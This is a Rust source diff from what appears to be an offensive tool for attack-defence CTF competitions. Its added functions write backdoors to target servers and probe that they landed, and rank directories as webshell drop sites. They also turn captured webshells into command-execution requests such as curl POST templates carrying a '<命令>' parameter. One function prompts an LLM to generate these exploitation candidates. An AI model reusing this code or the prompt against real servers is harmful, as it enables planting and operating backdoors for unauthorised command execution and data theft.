+            .trim();
+        let probe_ok = !pout.is_empty() && pout.starts_with(expect);
+        if !probe_ok {
+            notes.push(
+                "读回探活未命中（写失败/路径错/权限/base64 换行包装皆可能）——现场复核目标侧路径"
+                    .to_string(),
+            );
+            if pout.is_empty() {
+                notes.push("读回输出为空——目标侧文件多半未落盘".to_string());
+            }
+        }
+        notes.push("如需入册经 entry_add（kind=backdoor，url=部署路径的 Web 可达地址，exec 段照语言包参数声明）".to_string());
+        Ok(serde_json::json!({
+            "entry_id": entry_id,
+            "lang": lang,
+            "path": path,
+            "shell": shell,
+            "pass_chars": pl.chars().count(),
+            "rendered_chars": rendered.chars().count(),
+            "write_code": wcode,
+            "probe_ok": probe_ok,
+            "probe_output": pout.chars().take(64).collect::<String>(),
+            "notes": notes,
+        }))
+    }
+
+    /// 缴获→利用请求候选（capture_leverage 臂）：缴获内容（后门/源码）→
+    /// 利用请求候选。LLM 臂走宿主 llm_complete（lane=small 杂务链；同步
+    /// 阻塞——自持线程直呼不占宿主 async executor）；宿主未接线/模型失败/
+    /// 输出不可解析 → 已知形态机械兜底直出（参数名从缴获内容机械抠取）。
+    /// 候选只给引用不自动执行——落入口走 entry_update（UI 一键）。
+    pub fn capture_leverage(
+        &self,
+        capture_id: &str,
+        url: Option<&str>,
+    ) -> Result<serde_json::Value, String> {
+        // 急停前置直查（与探活/提交臂同构——LLM 臂是外部调用，fail-fast
+        // 在进线程前；JudgeFail::Estop 臂仍是纵深防御）。
+        if self.estop.load(Ordering::SeqCst) {
+            return Err("急停冻结中——先释放急停再生成利用候选".to_string());
+        }
+        let p = self.require_data_dir()?;
+        let c = CaptureStore::load(&p.captures_dir(), capture_id)?
+            .ok_or_else(|| format!("缴获不存在: {capture_id}"))?;
+        let content = CaptureStore::read_content(&p.captures_dir(), &c.rel_path)?;
+        let text = String::from_utf8_lossy(&content);
+        if text.trim().is_empty() {
+            return Err("缴获内容解码后为空白——无利用面可分析".to_string());
+        }
+        let excerpt: String = text.chars().take(LEVERAGE_EXCERPT_CHARS_CAP).collect();
+        let url = url.map(str::trim).filter(|s| !s.is_empty());
+        // LLM 臂：自持线程同步等（宿主 llm_complete 契约——禁宿主 async
+        // executor 线程直呼；join 无超时但宿主调用自带 timeout_ms 闸）。
+        // 只搬 name/kind 克隆进线程——c 与 text 后续兜底臂还要用。
+        let llm_attempt = {
+            let host = *self.host;
+            let name_owned = c.name.clone();
+            let kind_owned = c.kind.clone();
+            let url_owned = url.map(str::to_string);
+            std::thread::spawn(move || {
+                let req = serde_json::json!({
+                    "lane": "small",
+                    "messages": [{
+                        "role": "user",
+                        "content": leverage_prompt(&name_owned, &kind_owned, &excerpt, url_owned.as_deref()),
+                    }],
+                    "max_tokens": LEVERAGE_MAX_TOKENS,
+                    "timeout_ms": LEVERAGE_TIMEOUT_MS,
+                })
+                .to_string();
+                judge::host_llm_complete(&host, "gouchen", &req)
+            })
+            .join()
+        };
+        let mut notes = Vec::new();
+        let candidate = match llm_attempt {
+            Ok(Ok(reply)) => match leverage_parse(&reply.content, &c.name, url) {
+                Some(mut cand) => {
+                    let base = cand
+                        .get("reason")
+                        .and_then(|v| v.as_str())
+                        .unwrap_or("")
+                        .to_string();
+                    let model_tag = reply.model.as_deref().unwrap_or("");
+                    cand["reason"] = serde_json::json!(if model_tag.is_empty() {
+                        base
+                    } else {
+                        format!("{base}（模型 {model_tag}）")
+                    });
+                    notes.push(format!(
+                        "LLM 候选生成（lane=small，token in {} out {}）",
+                        reply.input_tokens, reply.output_tokens
+                    ));
+                    (cand, crate::model::leverage_source::LLM.to_string())
+                }
+                None => {
+                    notes.push("模型输出不可解析为候选 JSON——机械兜底直出".to_string());
+                    leverage_mechanical(&c.name, &text, url)
+                }
+            },
+            Ok(Err(judge::JudgeFail::Estop)) => {
+                return Err("急停冻结中——先释放急停再生成利用候选".to_string());
+            }
+            Ok(Err(judge::JudgeFail::NotWired)) => {
+                notes.push("宿主 llm_complete 未接线——机械兜底直出".to_string());
+                leverage_mechanical(&c.name, &text, url)
+            }
+            Ok(Err(judge::JudgeFail::ModelFailed(e))) => {
+                notes.push(format!("模型调用失败（{e}）——机械兜底直出"));
+                leverage_mechanical(&c.name, &text, url)
+            }
+            Ok(Err(judge::JudgeFail::Invalid(e))) => {
+                notes.push(format!("请求组装被宿主拒（{e}）——机械兜底直出"));
+                leverage_mechanical(&c.name, &text, url)
+            }
+            Err(_join) => {
+                notes.push("LLM 线程异常退出——机械兜底直出".to_string());
+                leverage_mechanical(&c.name, &text, url)
+            }
+        };
+        let (cand, source) = candidate;
+        Ok(serde_json::json!({
+            "capture_id": capture_id,
+            "source": source,
+            "candidate": cand,
+            "notes": notes,
+        }))
     }
 
     // -----------------------------------------------------------------------
@@ -3628,6 +6972,252 @@ const RECON_DIFF_DISPLAY_CAP: usize = 100;
 /// 敏感 snippet 字符帽（脱敏后的行上下文定位线索）。
 const RECON_SNIPPET_CAP: usize = 120;
 
+// ---------------------------------------------------------------------------
+// 执行通道与动作全集（批次三 A——单发执行循环 + 数据驱动动作）
+// ---------------------------------------------------------------------------
+
+/// 单发执行命令字符帽（经入口执行的命令不是脚本转储仓库）。
+const EXEC_CMD_CHARS_CAP: usize = 8192;
+/// 单发执行缺省总超时（秒；调用方可调 1..=60）。
+const EXEC_DEFAULT_TIMEOUT_SECS: u64 = 15;
+/// 动作运行史保留帽（数据目录文件数——超限裁最旧；流水线运行史同规）。
+const ACTION_RUNS_CAP: usize = 200;
+/// 运行记录单步输出字符帽（历史落档面——现场响应已有 64KB 体帽）。
+const ACTION_STEP_OUTPUT_CAP: usize = 2048;
+/// 流水线扇出单次目标帽（单契约 × ≤N 目标——大批量拆批发）。
+const PIPE_FANOUT_CAP: usize = 16;
+
+// ---------------------------------------------------------------------------
+// 后门生成与缴获利用（批次 E 纯函数与帽面）
+// ---------------------------------------------------------------------------
+
+/// 语言包模板文件名（<config>/language/<lang>/bd.tmpl——单一真相源）。
+const BD_TEMPLATE_FILE: &str = "bd.tmpl";
+/// 模板渲染后字节帽（b64 后 ≤5462 字符——写入命令进 EXEC_CMD_CHARS_CAP 帽内）。
+const BD_TEMPLATE_RENDER_BYTES_CAP: usize = 4 * 1024;
+/// 读回探活字节数（base64 后恰 24 字符——输出帽 2048 内余量充足）。
+const BD_PROBE_BYTES: usize = 16;
+/// 落点评估展示行帽（总数权威）。
+const BD_SITE_EVAL_ROWS_CAP: usize = 32;
+/// 目标侧命令解释器词表。
+const BD_SHELL_SH: &str = "sh";
+const BD_SHELL_CMD: &str = "cmd";
+const BD_SHELLS: [&str; 2] = [BD_SHELL_SH, BD_SHELL_CMD];
+/// 落点分类词表（机械规则段名——小写比对）。
+const BD_CLASS_WEBROOT: &str = "webroot";
+const BD_CLASS_WRITABLE: &str = "writable";
+const BD_CLASS_TMP: &str = "tmp";
+const BD_WEBROOT_SEGS: [&str; 9] = [
+    "www", "html", "htdocs", "public", "wwwroot", "webapps", "web", "publish", "app",
+];
+const BD_WRITABLE_SEGS: [&str; 12] = [
+    "upload",
+    "uploads",
+    "file",
+    "files",
+    "attach",
+    "attachment",
+    "data",
+    "media",
+    "static",
+    "download",
+    "asset",
+    "assets",
+];
+const BD_TMP_SEGS: [&str; 4] = ["tmp", "temp", "cache", "session"];
+/// 利用候选缴获内容截取字符帽（提示词供给面——语料不是整站镜像）。
+const LEVERAGE_EXCERPT_CHARS_CAP: usize = 4096;
+/// 利用候选 LLM 预算（lane=small 杂务链——短输出结构化候选）。
+const LEVERAGE_MAX_TOKENS: u64 = 1024;
+const LEVERAGE_TIMEOUT_MS: u64 = 60_000;
+
+/// 目录落点分类（bd_site_eval 机械规则内核）：段名小写比对三词表——
+/// webroot > writable > tmp 段级优先，类从不同段累计；返回 (类集, 命中段)。
+fn bd_class_dir(dir: &str) -> (Vec<&'static str>, Vec<String>) {
+    let mut classes: Vec<&'static str> = Vec::new();
+    let mut matched = Vec::new();
+    for seg in dir.split('/') {
+        let s = seg.to_ascii_lowercase();
+        let hit: Option<&'static str> = if BD_WEBROOT_SEGS.contains(&s.as_str()) {
+            Some(BD_CLASS_WEBROOT)
+        } else if BD_WRITABLE_SEGS.contains(&s.as_str()) {
+            Some(BD_CLASS_WRITABLE)
+        } else if BD_TMP_SEGS.contains(&s.as_str()) {
+            Some(BD_CLASS_TMP)
+        } else {
+            None
+        };
+        if let Some(c) = hit {
+            if !classes.contains(&c) {
+                classes.push(c);
+            }
+            matched.push(seg.to_string());
+        }
+    }
+    (classes, matched)
+}
+
+/// 利用候选提示词组装（全自造文本——clean-room 纪律）。缴获名/形态 +
+/// 内容截取 + 可选站点基址；输出契约 = 严格 JSON 七字段。
+fn leverage_prompt(name: &str, kind: &str, excerpt: &str, url: Option<&str>) -> String {
+    let mut s = String::new();
+    s.push_str("## 任务\n");
+    s.push_str(
+        "你是安全赛事（AWD/CTF）攻击面分析助手。下方是缴获的文件内容（可能是\
+        webshell/后门/源码）。给出调用它的利用请求候选，只输出一个 JSON 对象，\
+        不要输出任何其他文本或代码围栏。\n\n",
+    );
+    if let Some(u) = url {
+        s.push_str(&format!("## 站点基址（候选 url 字段以此为基）\n{u}\n\n"));
+    }
+    s.push_str("## 缴获内容\n");
+    s.push_str(&format!("文件名: {name}\n形态: {kind}\n"));
+    s.push_str("--- 内容截取 ---\n");
+    s.push_str(excerpt);
+    s.push_str("\n--- 截取结束 ---\n\n");
+    s.push_str("## 输出格式（严格 JSON，字段齐全）\n");
+    s.push_str(
+        r#"{"title":"候选标题（≤128字符）","method":"GET或POST","url":"调用地址（给基址时用基址拼；否则写 <入口地址待补>）","headers":{},"body_template":"请求体模板（GET 则空串；触发参数形如 gc=<命令>）","trigger_template":"触发模板（一行 curl/浏览器操作形态）","reason":"一句话依据（指明内容中哪个参数/入口支撑本候选）"}"#,
+    );
+    s
+}
+
+/// LLM 候选解析（宽容提取首尾大括号 + 字段钳位；失败 = None → 机械兜底）。
+fn leverage_parse(raw: &str, name: &str, url: Option<&str>) -> Option<serde_json::Value> {
+    let candidate = match (raw.find('{'), raw.rfind('}')) {
+        (Some(a), Some(b)) if b > a => &raw[a..=b],
+        _ => return None,
+    };
+    let v: serde_json::Value = serde_json::from_str(candidate).ok()?;
+    let g = |k: &str| -> Option<String> {
+        v.get(k)
+            .and_then(|x| x.as_str())
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty())
+    };
+    let title = g("title").map(|s| s.chars().take(128).collect::<String>())?;
+    let method = g("method")
+        .map(|m| http_client::normalize_method(&m))
+        .transpose()
+        .ok()?
+        .unwrap_or_else(|| "GET".to_string());
+    // url 允许空/缺席（空 = 落到操作员基址，见 url_final）——不按必填处理。
+    let cand_url = v
+        .get("url")
+        .and_then(|x| x.as_str())
+        .map(|s| s.trim().chars().take(512).collect::<String>())
+        .unwrap_or_default();
+    let body = g("body_template").unwrap_or_default();
+    if body.chars().count() > LEVERAGE_EXCERPT_CHARS_CAP {
+        return None;
+    }
+    let mut headers = serde_json::Map::new();
+    if let Some(m) = v.get("headers").and_then(|x| x.as_object()) {
+        for (k, val) in m.iter().take(16) {
+            if let Some(sv) = val.as_str() {
+                headers.insert(
+                    k.chars().take(64).collect::<String>(),
+                    serde_json::json!(sv.chars().take(256).collect::<String>()),
+                );
+            }
+        }
+    }
+    let trigger = g("trigger_template").map(|s| s.chars().take(512).collect::<String>())?;
+    let reason = g("reason").map(|s| s.chars().take(256).collect::<String>())?;
+    let url_final = match url {
+        Some(u) if cand_url.is_empty() || cand_url.contains("待补") => u.to_string(),
+        _ => cand_url,
+    };
+    Some(serde_json::json!({
+        "title": title,
+        "method": method,
+        "url": url_final,
+        "headers": headers,
+        "body_template": body,
+        "trigger_template": trigger,
+        "reason": reason,
+        "capture_name": name,
+    }))
+}
+
+/// 机械兜底候选（已知形态直出零 LLM）：从缴获内容机械抠触发参数名
+/// （`$_REQUEST/POST/GET['x']` / `Request("x")` / `Request["x"]` 三形态——
+/// 逐段扫描不引正则），抠到 = POST 体 `<param>=<命令>` 形态候选；抠不到 =
+/// 通用占位候选（参数名待人工修订）。候选只给引用不自动执行。
+fn leverage_mechanical(
+    name: &str,
+    content: &str,
+    url: Option<&str>,
+) -> (serde_json::Value, String) {
+    // 参数名抠取（三形态共一遍扫描——引号两种 + 双引号变体）。
+    let mut param: Option<String> = None;
+    for (open, close) in [("['", "']"), ("[\"", "\"]"), ("(", ")")] {
+        for sig in ["$_REQUEST", "$_POST", "$_GET", "Request"] {
+            let mut from = 0usize;
+            while let Some(i) = content[from..].find(sig) {
+                let abs = from + i + sig.len();
+                let rest = &content[abs.min(content.len())..];
+                let rest_trim = rest.trim_start();
+                if let Some(inner) = rest_trim.strip_prefix(open)
+                    && let Some(j) = inner.find(close)
+                {
+                    // 括号形态 `("x")` 引号在开闭括号内——提取后剥配对
+                    // 引号再校验（方括号形态 open/close 已含引号，剥空串
+                    // 无副作用）。
+                    let cand = inner[..j]
+                        .trim()
+                        .trim_matches(['"', '\''])
+                        .trim()
+                        .to_string();
+                    let ident_ok = !cand.is_empty()
+                        && cand.chars().count() <= 64
+                        && cand.chars().all(|c| c.is_ascii_alphanumeric() || c == '_');
+                    if ident_ok {
+                        param = Some(cand);
+                        break;
+                    }
+                }
+                from = abs;
+                if from >= content.len() {
+                    break;
+                }
+            }
+            if param.is_some() {
+                break;
+            }
+        }
+        if param.is_some() {
+            break;
+        }
+    }
+    let url_final = url.unwrap_or("<入口地址待补>");
+    let (method, body, trigger, reason) = match &param {
+        Some(p) => (
+            "POST",
+            format!("{p}=<命令>"),
+            format!("curl -s -X POST -d '{p}=<命令>' '{url_final}'"),
+            format!("内容中识别到触发参数 {p}——机械直出候选（操作员修订后使用）"),
+        ),
+        None => (
+            "GET",
+            String::new(),
+            format!("curl -s '{url_final}'"),
+            "未识别到触发参数——通用占位候选（参数名/命令位按缴获内容人工修订）".to_string(),
+        ),
+    };
+    let cand = serde_json::json!({
+        "title": format!("利用候选（机械兜底）：{name}"),
+        "method": method,
+        "url": url_final,
+        "headers": {},
+        "body_template": body,
+        "trigger_template": trigger,
+        "reason": reason,
+        "capture_name": name,
+    });
+    (cand, crate::model::leverage_source::MECHANICAL.to_string())
+}
+
 /// 扫描根解析（start_scan 与 recon_run 共享单一真相源）：档案默认根声明
 /// → 归一化 → 白名单（空 = 不限）→ 存在性。
 fn resolve_scan_root(profile: &Profile, config: &EngineConfig) -> Result<String, String> {
@@ -4042,6 +7632,19 @@ fn read_banner(mut stream: std::net::TcpStream, grace_ms: u64) -> Option<String>
         .trim()
         .to_string();
     if s.is_empty() { None } else { Some(s) }
+}
+
+/// 本机对外主 IP（UDP connect 探测——内核选路由不发包；多网卡/VPN 场景
+/// 下即目标可达面的本侧地址）。失败回落 127.0.0.1（诚实边界：容器/无路由
+/// 环境回环——目标拉不到时以 payload_status/pull 事件排障）。
+fn primary_local_ip() -> std::net::IpAddr {
+    if let Ok(sock) = std::net::UdpSocket::bind("0.0.0.0:0")
+        && sock.connect("8.8.8.8:80").is_ok()
+        && let Ok(addr) = sock.local_addr()
+    {
+        return addr.ip();
+    }
+    std::net::IpAddr::from([127, 0, 0, 1])
 }
 
 // ---------------------------------------------------------------------------
